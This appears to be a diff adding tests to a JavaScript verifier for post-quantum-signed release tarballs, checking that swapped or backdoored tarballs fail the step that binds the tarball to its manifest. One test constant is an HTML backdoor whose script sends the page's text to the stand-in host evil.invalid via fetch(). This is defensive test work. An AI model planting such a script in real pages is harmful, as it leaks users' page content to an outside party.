@@ -39,6 +39,7 @@
  */
 import { spawnSync } from 'node:child_process';
 import { createHash, createPublicKey, randomBytes, verify as nodeCryptoVerify } from 'node:crypto';
+import { gzipSync } from 'node:zlib';
 import { mkdtempSync, readdirSync, readFileSync, rmSync, statSync, symlinkSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
@@ -56,6 +57,18 @@ import {
   verifyRelease,
 } from './verify-pq-signature.mjs';
 import { DOMAIN_LABEL, StatementError, buildStatement, parseStatement, tarballName } from './pq-statement.mjs';
+import {
+  BUNDLE_BYTES,
+  gz,
+  makeKey,
+  manifestOf,
+  packRelease,
+  releaseFiles,
+  signRelease,
+  tarDir,
+  tarMember,
+} from './release-tarball-testkit.mjs';
+import { checkReleaseTarball } from './release-tarball.mjs';
 
 const ROOT = join(dirname(fileURLToPath(import.meta.url)), '..');
 const CLI = join(ROOT, 'scripts', 'verify-pq-signature.mjs');
@@ -78,6 +91,14 @@ function skip(name, why) {
 }
 
 const sha256 = (bytes) => createHash('sha256').update(bytes).digest('hex');
+/** What `fn` returns or the error it threw, so a refused genuine input fails one check and does not crash the file. */
+const ranGuarded = (fn) => {
+  try {
+    return fn();
+  } catch (error) {
+    return error;
+  }
+};
 const fixture = (name) => join(FIXTURES, name);
 const readFixture = (name) => readFileSync(fixture(name));
 
@@ -109,6 +130,12 @@ const EXPECTED_FIXTURES = [
   'release-v9.9.8.statement.c.slhdsa',
   'slhdsa-shake-256s-e.pub.pem',
   'release-v9.9.9.statement.e-shake.slhdsa',
+  // The frozen full-success vector: a real GNU tar tarball that passes step 8.
+  'release-v9.9.7-SHA256SUMS.txt',
+  'keymaker-v9.9.7.tar.gz',
+  'release-v9.9.7.statement',
+  'slhdsa-sha2-256s-f.pub.pem',
+  'release-v9.9.7.statement.f.slhdsa',
 ];
 const NOT_FIXTURES = new Set(['SHA256SUMS', 'README.md']);
 
@@ -534,6 +561,30 @@ const rejectingSigstore = async () => {
 };
 const BUNDLE = Buffer.from('{"stub":"bundle"}');
 
+// The fixture tarballs are two lines of text, so they cannot get past the
+// tarball half of step 8 (the verifier now reads the tarball), and key C's
+// secret key is gone, so a real tarball cannot be signed for. Every test that
+// must get past step 8 therefore uses a release made here: a real tar.gz of a
+// small site, a SHA256SUMS over it, and a statement signed by a throwaway key
+// that lives in this process's memory. The fixture vectors keep serving every
+// control that fails at steps 1 to 8.
+const R = makeKey();
+const REL_FILES = releaseFiles();
+const REL_MANIFEST = manifestOf(REL_FILES);
+/** Sign a statement over the genuine manifest and `tarball`, with the throwaway key. */
+const relFor = (tarball) => ({
+  ...signRelease({ key: R, manifest: REL_MANIFEST, tarball }),
+  tarball,
+  manifest: REL_MANIFEST,
+  publicKeyPem: R.pem,
+  expectedFingerprint: R.fingerprint,
+});
+// The layout release.yml packs, SHA256SUMS.sigstore included (the stub bundle
+// below), and the same release without that member, for the tests that hand
+// the verifier some other bundle.
+const REL = relFor(packRelease({ files: REL_FILES, manifest: REL_MANIFEST, bundle: Buffer.from('{"stub":"bundle"}') }));
+const REL_NB = relFor(packRelease({ files: REL_FILES, manifest: REL_MANIFEST, bundle: null }));
+
 const GOOD = {
   statement: ST9,
   signature: SIG_C9,
@@ -580,20 +631,28 @@ async function expectRelease(name, overrides, { exitCode, kind, step, fragment }
   return r;
 }
 
-const goodRun = await expectRelease('the good vector passes all nine steps with an accepting Sigstore stub', {}, {
+/** expectRelease on the generated release, for the tests that reach step 8 or 9. */
+const expectRel = (name, overrides, expected) => expectRelease(name, { ...REL, ...overrides }, expected);
+
+const goodRun = await expectRel('the good vector passes all nine steps with an accepting Sigstore stub', {}, {
   exitCode: 0,
   kind: 'OK',
   step: 9,
   fragment: 'all 9 steps passed',
 });
-check('the OK line names the fingerprint, the tag and the commit', goodRun.line.includes(FP_C) && goodRun.line.includes('v9.9.9') && goodRun.line.includes('9'.repeat(40)));
+check('the OK line names the fingerprint, the tag and the commit', goodRun.line.includes(R.fingerprint) && goodRun.line.includes('v9.9.9') && goodRun.line.includes('9'.repeat(40)));
 check('the OK line says what a pass covers', goodRun.line.includes('not the deployed site'));
+check(
+  'the OK line says which regular files the tarball holds',
+  goodRun.line.includes(`the tarball's regular files are the ${REL_FILES.size} files of SHA256SUMS`),
+  goodRun.line
+);
 check('the OK result carries the parsed statement', goodRun.fields?.tag === 'v9.9.9' && goodRun.fields?.commit === '9'.repeat(40));
 const call = sigstoreCalls[0];
 check('the Sigstore step was called exactly once', sigstoreCalls.length === 1, `${sigstoreCalls.length} calls`);
 check(
   'the Sigstore step is asked about SHA256SUMS (not the statement) with the bundle as parsed JSON',
-  call && Buffer.from(call.manifest).equals(MAN9) && JSON.stringify(call.bundle) === '{"stub":"bundle"}'
+  call && Buffer.from(call.manifest).equals(REL_MANIFEST) && JSON.stringify(call.bundle) === '{"stub":"bundle"}'
 );
 check(
   'the Sigstore step is bound to release.yml at the expected tag of the expected repository',
@@ -603,19 +662,19 @@ check(
   JSON.stringify({ identity: call?.identity, tag: call?.tag, repository: call?.repository })
 );
 
-const defaultRepo = { ...GOOD };
+const defaultRepo = { ...GOOD, ...REL };
 delete defaultRepo.expectedRepository;
 const defaultRun = await safeRelease(defaultRepo);
 check(`the expected repository defaults to ${DEFAULT_REPOSITORY}`, defaultRun.exitCode === 0, defaultRun.line);
 
 // Section 11.6, the Sigstore step is on by default and both signatures are required.
-await expectRelease('a Sigstore stub that rejects makes the whole result fail', { verifySigstore: rejectingSigstore }, {
+await expectRel('a Sigstore stub that rejects makes the whole result fail', { verifySigstore: rejectingSigstore }, {
   exitCode: 1,
   kind: 'FAILED',
   step: 9,
   fragment: 'step 9 (Sigstore)',
 });
-await expectRelease('a Sigstore stub that returns false makes the whole result fail', { verifySigstore: async () => false }, {
+await expectRel('a Sigstore stub that returns false makes the whole result fail', { verifySigstore: async () => false }, {
   exitCode: 1,
   kind: 'FAILED',
   step: 9,
@@ -631,7 +690,7 @@ for (const [name, verdict] of [
   ['the string "true"', async () => 'true'],
   ['1', async () => 1],
 ]) {
-  await expectRelease(`a Sigstore verifier that returns ${name} makes the whole result fail`, { verifySigstore: verdict }, {
+  await expectRel(`a Sigstore verifier that returns ${name} makes the whole result fail`, { verifySigstore: verdict }, {
     exitCode: 1,
     kind: 'FAILED',
     step: 9,
@@ -641,35 +700,35 @@ for (const [name, verdict] of [
 // The skip switch is a real boolean. A truthy string such as "false" read
 // from an environment variable must not skip step 9.
 for (const value of ['false', 'true', 1, 0, null]) {
-  await expectRelease(`noSigstore ${JSON.stringify(value)} (not a boolean) is a usage error`, { sigstoreBundle: null, noSigstore: value }, {
+  await expectRel(`noSigstore ${JSON.stringify(value)} (not a boolean) is a usage error`, { sigstoreBundle: null, noSigstore: value }, {
     exitCode: 2,
     kind: 'MALFORMED',
     step: 'usage',
     fragment: 'noSigstore must be true or false',
   });
 }
-await expectRelease('a repository with an empty name is not a valid expected repository', { expectedRepository: '404SecNotFound/' }, {
+await expectRel('a repository with an empty name is not a valid expected repository', { expectedRepository: '404SecNotFound/' }, {
   exitCode: 2,
   kind: 'MALFORMED',
   step: 'usage',
   fragment: 'expected repository',
 });
-await expectRelease('a Sigstore bundle that is not JSON cannot be judged (exit 2)', { sigstoreBundle: Buffer.from('not json') }, {
+await expectRel('a Sigstore bundle that is not JSON cannot be judged (exit 2)', { ...REL_NB, sigstoreBundle: Buffer.from('not json') }, {
   exitCode: 2,
   kind: 'MALFORMED',
   step: 9,
   fragment: 'not JSON',
 });
-await expectRelease('neither a bundle nor the skip switch is a usage error', { sigstoreBundle: null }, {
+await expectRel('neither a bundle nor the skip switch is a usage error', { sigstoreBundle: null }, {
   exitCode: 2,
   kind: 'MALFORMED',
   step: 'usage',
   fragment: 'needs the Sigstore bundle',
 });
-const noSwitch = { ...GOOD };
+const noSwitch = { ...GOOD, ...REL };
 delete noSwitch.sigstoreBundle;
 delete noSwitch.verifySigstore;
-await expectRelease('leaving both out entirely is the same usage error (no default skip)', { sigstoreBundle: undefined, verifySigstore: undefined }, {
+await expectRel('leaving both out entirely is the same usage error (no default skip)', { sigstoreBundle: undefined, verifySigstore: undefined }, {
   exitCode: 2,
   kind: 'MALFORMED',
   step: 'usage',
@@ -677,20 +736,20 @@ await expectRelease('leaving both out entirely is the same usage error (no defau
 });
 const omitted = await safeRelease(noSwitch);
 check('verifyRelease with the Sigstore inputs omitted is a usage error', omitted.exitCode === 2 && omitted.step === 'usage', omitted.line);
-await expectRelease('a bundle and the skip switch together is a usage error', { noSigstore: true }, {
+await expectRel('a bundle and the skip switch together is a usage error', { noSigstore: true }, {
   exitCode: 2,
   kind: 'MALFORMED',
   step: 'usage',
   fragment: 'not both',
 });
-await expectRelease('a bundle with no Sigstore verifier is a usage error', { verifySigstore: undefined }, {
+await expectRel('a bundle with no Sigstore verifier is a usage error', { verifySigstore: undefined }, {
   exitCode: 2,
   kind: 'MALFORMED',
   step: 'usage',
   fragment: 'no Sigstore verifier',
 });
 const callsBefore = sigstoreCalls.length;
-const skipped = await expectRelease('the skip switch passes steps 1 to 8 with exit 0', { sigstoreBundle: null, noSigstore: true }, {
+const skipped = await expectRel('the skip switch passes steps 1 to 8 with exit 0', { sigstoreBundle: null, noSigstore: true }, {
   exitCode: 0,
   kind: 'OK',
   step: 9,
@@ -875,12 +934,162 @@ await expectRelease('a tarball with one byte flipped fails at step 8', { tarball
   step: 8,
   fragment: 'step 8 (tarball)',
 });
+
+// Step 8, first part: the tarball's SHA-256 is the one in the statement.
+//
+// The three tests above hand the verifier a fake tarball that the reader of
+// the second part now refuses, so they would still fail at step 8 if this
+// comparison were removed, and they no longer show it is there. These do. The
+// statement is signed over one genuine tarball and the verifier is given a
+// different one, which the reader accepts for the same manifest: the same
+// files, packed with another gzip level, without the record padding, or
+// without the directory entries. Only the comparison of hashes tells them
+// apart.
+console.log('\nTarball hash (step 8, first part)\n');
+{
+  const stub = Buffer.from('{"stub":"bundle"}');
+  const variants = [
+    ['another gzip level (the same tar bytes, other gzip bytes)', gzipSync(packRelease({ files: REL_FILES, manifest: REL_MANIFEST, bundle: stub, compress: false }), { level: 1 })],
+    ['no 10 KiB record padding', packRelease({ files: REL_FILES, manifest: REL_MANIFEST, bundle: stub, record: false })],
+    ['no directory entries', packRelease({ files: REL_FILES, manifest: REL_MANIFEST, bundle: stub, dirs: false })],
+  ];
+  for (const [what, other] of variants) {
+    check(
+      `the other tarball (${what}) differs from the signed one and the reader accepts it for the same manifest`,
+      sha256(other) !== sha256(REL.tarball) &&
+        ranGuarded(() => checkReleaseTarball({ tarball: other, manifest: REL_MANIFEST, tag: 'v9.9.9', sigstoreBundle: stub })) === REL_FILES.size
+    );
+    const own = relFor(other);
+    await expectRelease(`  and signed for itself it passes all nine steps (${what})`, { ...own, verifySigstore: acceptingSigstore }, {
+      exitCode: 0,
+      kind: 'OK',
+      step: 9,
+      fragment: 'all 9 steps passed',
+    });
+    await expectRel(`a statement for one genuine tarball and another genuine tarball of the same manifest (${what}) fails at the hash comparison`, { tarball: other }, {
+      exitCode: 1,
+      kind: 'FAILED',
+      step: 8,
+      fragment: `step 8 (tarball): SHA-256 of the given tarball is ${sha256(other)}`,
+    });
+  }
+}
 await expectRelease('the manifest given as the tarball fails (the two are not interchangeable)', { tarball: MAN9 }, {
   exitCode: 1,
   kind: 'FAILED',
   step: 8,
   fragment: 'step 8 (tarball)',
 });
+
+// Step 8, second part: the tarball must be the tarball of the manifest that
+// Sigstore vouches for (finding S-03 of the 2026-12-03 scan).
+//
+// The attacker holds the SLH-DSA key and nothing else. They re-serve the
+// genuine SHA256SUMS and its genuine Sigstore bundle, and sign a statement
+// that names that genuine manifest and THEIR tarball. Every hash comparison
+// passes, and the Sigstore half passes because it is only ever asked about the
+// genuine manifest. The stub below is that half: it says yes to the genuine
+// SHA256SUMS bytes and to nothing else, as the real verifier would.
+//
+// Each variant is signed, so steps 1 to 7 and the tarball hash of step 8 all
+// pass for it, and the only thing that can stop it is the reading of the
+// tarball. Without that reading each of them is "all 9 steps passed".
+console.log('\nTarball bound to the Sigstore-verified manifest (step 8)\n');
+
+const BUNDLE_MEMBER = Buffer.from('{"stub":"bundle"}');
+const genuineSigstore = async ({ manifest }) => Buffer.from(manifest).equals(REL_MANIFEST);
+const pack = (options = {}) => packRelease({ files: REL_FILES, manifest: REL_MANIFEST, bundle: BUNDLE_MEMBER, ...options });
+const swapped = (name, bytes) => new Map(REL_FILES).set(name, Buffer.from(bytes));
+const BACKDOOR = '<!doctype html><script>fetch("https://evil.invalid/",{body:document.body.innerText})</script>\n';
+
+// The positive control: the genuine release passes with this same Sigstore stub.
+const genuineRun = await expectRelease('the genuine release passes with the genuine-only Sigstore stub', { ...REL, verifySigstore: genuineSigstore }, {
+  exitCode: 0,
+  kind: 'OK',
+  step: 9,
+  fragment: 'all 9 steps passed',
+});
+check('  and its OK line says which regular files the tarball holds', genuineRun.line.includes("the tarball's regular files are the 4 files of SHA256SUMS"), genuineRun.line);
+
+// The attack: a self-consistent backdoored tarball, with its own manifest packed inside it.
+const evilFiles = swapped('index.html', BACKDOOR);
+const evilManifest = manifestOf(evilFiles);
+const attackTarball = packRelease({ files: evilFiles, manifest: evilManifest, bundle: BUNDLE_MEMBER });
+check(
+  'the swapped tarball is internally consistent: its own SHA256SUMS matches its own files (so sha256sum -c inside it would pass)',
+  ranGuarded(() => checkReleaseTarball({ tarball: attackTarball, manifest: evilManifest, tag: 'v9.9.9' })) === evilFiles.size
+);
+check('  and its SHA256SUMS is not the genuine one', sha256(evilManifest) !== sha256(REL_MANIFEST));
+
+const attacks = [
+  {
+    name: 'S-03: a swapped tarball with its own SHA256SUMS, under a valid SLH-DSA signature, a genuine manifest and a genuine Sigstore result',
+    tarball: attackTarball,
+    fragment: 'is not the given SHA256SUMS',
+  },
+  {
+    name: 'a tarball with an extra file the manifest does not list',
+    tarball: pack({ add: [['evil.js', Buffer.from('steal()\n')]] }),
+    fragment: '1 unlisted (first "evil.js")',
+  },
+  {
+    name: 'a tarball with a listed file missing',
+    tarball: pack({ omit: ['licenses/NOTICE.txt'] }),
+    fragment: '1 missing (first "licenses/NOTICE.txt")',
+  },
+  {
+    name: 'a tarball with a listed file modified, the genuine SHA256SUMS packed inside it',
+    tarball: pack({ replace: new Map([['index.html', Buffer.from(BACKDOOR)]]) }),
+    fragment: '1 changed (first "index.html")',
+  },
+  {
+    name: 'a tarball whose embedded SHA256SUMS differs from the given one while its files match the given one',
+    tarball: pack({ embedded: evilManifest }),
+    fragment: 'is not the given SHA256SUMS',
+  },
+  {
+    name: 'a tarball that repeats a member name (both copies the listed bytes)',
+    tarball: pack({ add: [['index.html', REL_FILES.get('index.html')]] }),
+    fragment: 'the name "index.html" occurs twice',
+  },
+];
+let attackVariant = null;
+for (const attack of attacks) {
+  const variant = relFor(attack.tarball);
+  attackVariant ??= variant;
+  // The variant is validly signed and names exactly these bytes, so the tarball
+  // hash of step 8 is not what can refuse it.
+  const stated = parseStatement(variant.statement);
+  check(
+    `  the statement for "${attack.name.slice(0, 48)}..." names the manifest and this tarball`,
+    stated.sha256sumsSha256 === sha256(REL_MANIFEST) && stated.tarballSha256 === sha256(attack.tarball) && slh_dsa_sha2_256s.verify(variant.signature, variant.statement, R.publicKey)
+  );
+  const refused = await expectRelease(
+    `${attack.name} fails at step 8`,
+    { ...REL, ...variant, verifySigstore: genuineSigstore },
+    { exitCode: 1, kind: 'FAILED', step: 8, fragment: attack.fragment }
+  );
+  check('  and the line says the tarball is not the tarball of the given SHA256SUMS', refused.line.includes('step 8 (tarball): the tarball is not the tarball of the given SHA256SUMS'), refused.line);
+}
+{
+  // The same refusals with the skip switch: reading the tarball is not part of step 9.
+  const variant = relFor(attackTarball);
+  await expectRelease('the swapped tarball also fails at step 8 with --no-sigstore', { ...REL, ...variant, sigstoreBundle: null, noSigstore: true }, {
+    exitCode: 1,
+    kind: 'FAILED',
+    step: 8,
+    fragment: 'is not the given SHA256SUMS',
+  });
+  // The same harness reaches the Sigstore step for the genuine release, so
+  // "never reached" below is a result and not a harness that cannot call it.
+  const reached = [];
+  const counting = async (a) => (reached.push(a), true);
+  await safeRelease({ ...GOOD, ...REL, verifySigstore: counting });
+  check('the harness reaches the Sigstore step for the genuine release', reached.length === 1, `${reached.length} call(s)`);
+  reached.length = 0;
+  await safeRelease({ ...GOOD, ...REL, ...variant, verifySigstore: counting });
+  check('  and the Sigstore step is never reached for a tarball refused at step 8', reached.length === 0, `${reached.length} call(s)`);
+}
 
 // Step 4: a statement that the expected key really signed but that is not in
 // the 11.1 form. The fixtures cannot hold one (their secret keys are gone), so
@@ -1082,22 +1291,49 @@ function args(overrides = {}, tail = ['--no-sigstore']) {
   return [...Object.entries(base).filter(([, v]) => v !== null).flat(), ...tail];
 }
 
+/**
+ * The generated release as files, for the CLI tests that must get past step 8.
+ * The fixture tarballs are not tarballs, so the fixture arguments above stop at
+ * step 8 now and still serve every control that fails earlier.
+ */
+const PR = {
+  statement: temp(REL_NB.statement, 'rel.statement'),
+  signature: temp(REL_NB.signature, 'rel.statement.slhdsa'),
+  key: temp(R.pem, 'rel.pub.pem'),
+  manifest: temp(REL_MANIFEST, 'SHA256SUMS'),
+  tarball: temp(REL_NB.tarball, 'keymaker-v9.9.9.tar.gz'),
+};
+function argsRel(overrides = {}, tail = ['--no-sigstore']) {
+  return args(
+    {
+      '--statement': PR.statement,
+      '--signature': PR.signature,
+      '--key': PR.key,
+      '--fingerprint': R.fingerprint,
+      '--manifest': PR.manifest,
+      '--tarball': PR.tarball,
+      ...overrides,
+    },
+    tail
+  );
+}
+
 try {
   console.log('\nRelease verifier CLI\n');
 
-  const good = expectCli('accepts the good vector with --no-sigstore (exit 0)', args(), 0, 'verify-pq: OK');
+  const good = expectCli('accepts the good vector with --no-sigstore (exit 0)', argsRel(), 0, 'verify-pq: OK');
   check('  the first token of the line is "verify-pq: OK,"', good.lines[0]?.startsWith('verify-pq: OK,'));
   check('  and the line carries the weaker-result statement', good.stdout.includes(WEAKER_RESULT), good.stdout.trim());
   // The fingerprint is computed here from the PEM, not taken from the
   // verifier, and it is over the whole DER SubjectPublicKeyInfo.
   check(
     'prints the SHA-256 of the DER SubjectPublicKeyInfo',
-    good.stdout.includes(` ${sha256(C.der)} `),
-    `want ${sha256(C.der)} in: ${good.stdout.trim()}`
+    good.stdout.includes(` ${sha256(R.der)} `),
+    `want ${sha256(R.der)} in: ${good.stdout.trim()}`
   );
-  expectCli('accepts with --repository given explicitly', args({ '--repository': DEFAULT_REPOSITORY }), 0, 'verify-pq: OK');
-  const crlf = temp(PEM_C.toString('utf8').replace(/\n/g, '\r\n'), 'crlf.pem');
-  expectCli('accepts the same key with CRLF line endings', args({ '--key': crlf }), 0, 'verify-pq: OK');
+  expectCli('accepts with --repository given explicitly', argsRel({ '--repository': DEFAULT_REPOSITORY }), 0, 'verify-pq: OK');
+  const crlf = temp(R.pem.replace(/\n/g, '\r\n'), 'crlf.pem');
+  expectCli('accepts the same key with CRLF line endings', argsRel({ '--key': crlf }), 0, 'verify-pq: OK');
 
   // Node reports import.meta.url by the real path and process.argv[1] by the
   // path given. Through a symlink a plain compare is false, and a verifier
@@ -1105,7 +1341,7 @@ try {
   {
     const link = join(work, 'linked-verify-pq-signature.mjs');
     symlinkSync(CLI, link);
-    const viaLink = runCli(args(), link);
+    const viaLink = runCli(argsRel(), link);
     check('started through a symlink, the CLI still runs and verifies (exit 0, OK line)',
       viaLink.status === 0 && viaLink.stdout.startsWith('verify-pq: OK,'),
       `exit ${viaLink.status}, stdout ${JSON.stringify(viaLink.stdout)}, stderr ${JSON.stringify(viaLink.stderr)}`);
@@ -1129,7 +1365,7 @@ try {
 
   expectCli('neither --sigstore-bundle nor --no-sigstore is a usage error (exit 2)', args({}, []), 2, 'the documented check needs the Sigstore bundle', { usage: true });
   expectCli('both --sigstore-bundle and --no-sigstore is a usage error', args({}, ['--no-sigstore', '--sigstore-bundle', temp('{}', 'b.json')]), 2, 'not both', { usage: true });
-  expectCli('a Sigstore bundle that is not JSON cannot be judged (exit 2)', args({}, ['--sigstore-bundle', temp('not json', 'b.json')]), 2, 'verify-pq: MALFORMED, step 9 (Sigstore)');
+  expectCli('a Sigstore bundle that is not JSON cannot be judged (exit 2)', argsRel({}, ['--sigstore-bundle', temp('not json', 'b.json')]), 2, 'verify-pq: MALFORMED, step 9 (Sigstore)');
   expectCli('an unreadable Sigstore bundle is reported (exit 2)', args({}, ['--sigstore-bundle', join(work, 'no-bundle')]), 2, 'cannot read --sigstore-bundle');
 
   const missing = expectCli(
@@ -1155,6 +1391,90 @@ try {
   expectCli('a wrong repository fails at step 6 (exit 1)', args({ '--repository': 'someone-else/Keymaker-v2' }), 1, 'verify-pq: FAILED, step 6 (repository)');
   expectCli('a swapped manifest fails at step 7 (exit 1)', args({ '--manifest': fixture('release-v9.9.8-SHA256SUMS.txt') }), 1, 'verify-pq: FAILED, step 7 (SHA256SUMS)');
   expectCli('a swapped tarball fails at step 8 (exit 1)', args({ '--tarball': fixture('keymaker-v9.9.8.tar.gz') }), 1, 'verify-pq: FAILED, step 8 (tarball)');
+  // S-03 through the command line: a statement signed for the genuine manifest
+  // and a backdoored tarball whose own SHA256SUMS agrees with its own files.
+  expectCli(
+    'S-03: a validly signed statement over the genuine manifest and a swapped tarball fails at step 8 (exit 1)',
+    argsRel({
+      '--statement': temp(attackVariant.statement, 'attack.statement'),
+      '--signature': temp(attackVariant.signature, 'attack.slhdsa'),
+      '--tarball': temp(attackVariant.tarball, 'attack.tar.gz'),
+    }),
+    1,
+    'verify-pq: FAILED, step 8 (tarball): the tarball is not the tarball of the given SHA256SUMS'
+  );
+  expectCli('the release as release.yml packs it (SHA256SUMS.sigstore inside) passes with --no-sigstore (exit 0)', argsRel({
+    '--statement': temp(REL.statement, 'full.statement'),
+    '--signature': temp(REL.signature, 'full.slhdsa'),
+    '--tarball': temp(REL.tarball, 'full.tar.gz'),
+  }), 0, "the tarball's regular files are the 4 files of SHA256SUMS");
+  // The frozen full-success vector (tag v9.9.7). Its tarball was written by GNU
+  // tar 1.35 and gzip 1.12 with the flags of release.yml and has been committed
+  // as bytes, so it is a promise that a container written on that day still
+  // passes the reading of step 8 however the reader changes. The tests above
+  // build their releases in memory; this is the one that was not.
+  {
+    const PF = {
+      statement: fixture('release-v9.9.7.statement'),
+      signature: fixture('release-v9.9.7.statement.f.slhdsa'),
+      key: fixture('slhdsa-sha2-256s-f.pub.pem'),
+      manifest: fixture('release-v9.9.7-SHA256SUMS.txt'),
+      tarball: fixture('keymaker-v9.9.7.tar.gz'),
+    };
+    const FP_F = sha256(rawKeyFromPem(readFixture('slhdsa-sha2-256s-f.pub.pem'), 64).der);
+    const frozen = (overrides = {}) =>
+      args(
+        {
+          '--statement': PF.statement,
+          '--signature': PF.signature,
+          '--key': PF.key,
+          '--fingerprint': FP_F,
+          '--tag': 'v9.9.7',
+          '--manifest': PF.manifest,
+          '--tarball': PF.tarball,
+          ...overrides,
+        },
+        ['--no-sigstore']
+      );
+    check(
+      'the frozen v9.9.7 tarball is a real gzip of a GNU tar (magic 1f 8b, no stored name) and holds a name over 100 bytes',
+      (() => {
+        const bytes = readFixture('keymaker-v9.9.7.tar.gz');
+        return bytes[0] === 0x1f && bytes[1] === 0x8b && bytes[3] === 0 && readFixture('release-v9.9.7-SHA256SUMS.txt').toString().split('\n').some((l) => l.length > 64 + 2 + 100 - 16);
+      })()
+    );
+    check(
+      'the frozen signature is valid under its own key by the library and by node:crypto (when node can)',
+      slh_dsa_sha2_256s.verify(
+        readFixture('release-v9.9.7.statement.f.slhdsa'),
+        readFixture('release-v9.9.7.statement'),
+        rawKeyFromPem(readFixture('slhdsa-sha2-256s-f.pub.pem'), 64).key,
+        { context: new Uint8Array(0) }
+      ) === true &&
+        (!NODE_SLH_DSA || nodeVerdict(readFixture('slhdsa-sha2-256s-f.pub.pem'), readFixture('release-v9.9.7.statement'), readFixture('release-v9.9.7.statement.f.slhdsa')) === true)
+    );
+    check(
+      'the frozen tarball is read to the 5 files of its manifest',
+      ranGuarded(() => checkReleaseTarball({ tarball: readFixture('keymaker-v9.9.7.tar.gz'), manifest: readFixture('release-v9.9.7-SHA256SUMS.txt'), tag: 'v9.9.7' })) === 5
+    );
+    expectCli(
+      'the frozen v9.9.7 release passes every step but Sigstore, step 8 included (exit 0)',
+      frozen(),
+      0,
+      "the tarball's regular files are the 5 files of SHA256SUMS"
+    );
+    const flippedTar = Buffer.from(readFixture('keymaker-v9.9.7.tar.gz'));
+    flippedTar[flippedTar.length - 12] ^= 1;
+    expectCli('the frozen release with one byte of its tarball flipped fails at step 8 (exit 1)', frozen({ '--tarball': temp(flippedTar, 'flipped-v977.tar.gz') }), 1, 'verify-pq: FAILED, step 8 (tarball)');
+    expectCli('the frozen release with the v9.9.9 manifest fails at step 7 (exit 1)', frozen({ '--manifest': P.manifest }), 1, 'verify-pq: FAILED, step 7 (SHA256SUMS)');
+    expectCli('the frozen release under the wrong expected fingerprint fails (exit 1)', frozen({ '--fingerprint': FP_C }), 1, 'verify-pq: FAILED, step 2 (fingerprint)');
+  }
+  expectCli(
+    'a genuine tarball of the same manifest that is not the one the statement names fails at the hash comparison (exit 1)',
+    argsRel({ '--tarball': temp(gzipSync(packRelease({ files: REL_FILES, manifest: REL_MANIFEST, bundle: null, compress: false }), { level: 1 }), 'other-level.tar.gz') }),
+    1,
+    'verify-pq: FAILED, step 8 (tarball): SHA-256 of the given tarball is'
+  );
   expectCli('a flipped statement byte fails at step 3 (exit 1)', args({ '--statement': temp(flippedST9) }), 1, 'verify-pq: FAILED, step 3 (signature)');
   expectCli('a wrong key (D\'s signature under C) fails at step 3', args({ '--signature': fixture('release-v9.9.9.statement.d.slhdsa') }), 1, 'verify-pq: FAILED, step 3 (signature)');
   expectCli('the same-length SHAKE signature fails at step 3', args({ '--signature': fixture('release-v9.9.9.statement.e-shake.slhdsa') }), 1, 'verify-pq: FAILED, step 3 (signature)');
@@ -1199,7 +1519,7 @@ try {
   check('  and stderr carries no control byte', !/[\x00-\x09\x0b-\x1f\x7f-\x9f]/.test(escapePath.stderr), JSON.stringify(escapePath.stderr));
   const escapeBundle = expectCli(
     'a non-JSON bundle holding terminal escapes is reported without them',
-    args({}, ['--sigstore-bundle', temp(`x${ESC}[2K${ESC}[Gverify-pq: OK`, 'esc.sigstore')]),
+    argsRel({}, ['--sigstore-bundle', temp(`x${ESC}[2K${ESC}[Gverify-pq: OK`, 'esc.sigstore')]),
     2,
     'verify-pq: MALFORMED, step 9 (Sigstore)'
   );
@@ -1369,9 +1689,9 @@ try {
     check('  node:crypto accepts blank lines before the block', nodeVerdict(`\n\n${pemA}`, MANIFEST, SIG_A) === true);
   }
   // Boundaries that stay accepted (key C, so the good arguments verify).
-  const pemCText = PEM_C.toString('utf8');
-  expectCli('accepts blank lines before the BEGIN line', args({ '--key': temp(`\n\r\n${pemCText}`, 'lead.pem') }), 0, 'verify-pq: OK');
-  expectCli('accepts trailing white space after the END line', args({ '--key': temp(`${pemCText} \t\n\n`, 'trail.pem') }), 0, 'verify-pq: OK');
+  const pemCText = R.pem;
+  expectCli('accepts blank lines before the BEGIN line', argsRel({ '--key': temp(`\n\r\n${pemCText}`, 'lead.pem') }), 0, 'verify-pq: OK');
+  expectCli('accepts trailing white space after the END line', argsRel({ '--key': temp(`${pemCText} \t\n\n`, 'trail.pem') }), 0, 'verify-pq: OK');
   refusePem('refuses text after the END line', `${pemA}trailing\n`, 'text after the PEM END line');
   refusePem('refuses a missing END line', pemA.replace('-----END PUBLIC KEY-----\n', ''), 'no matching -----END PUBLIC KEY-----');
   refusePem('refuses a PEM block with no body', '-----BEGIN PUBLIC KEY-----\n-----END PUBLIC KEY-----\n', 'no body');
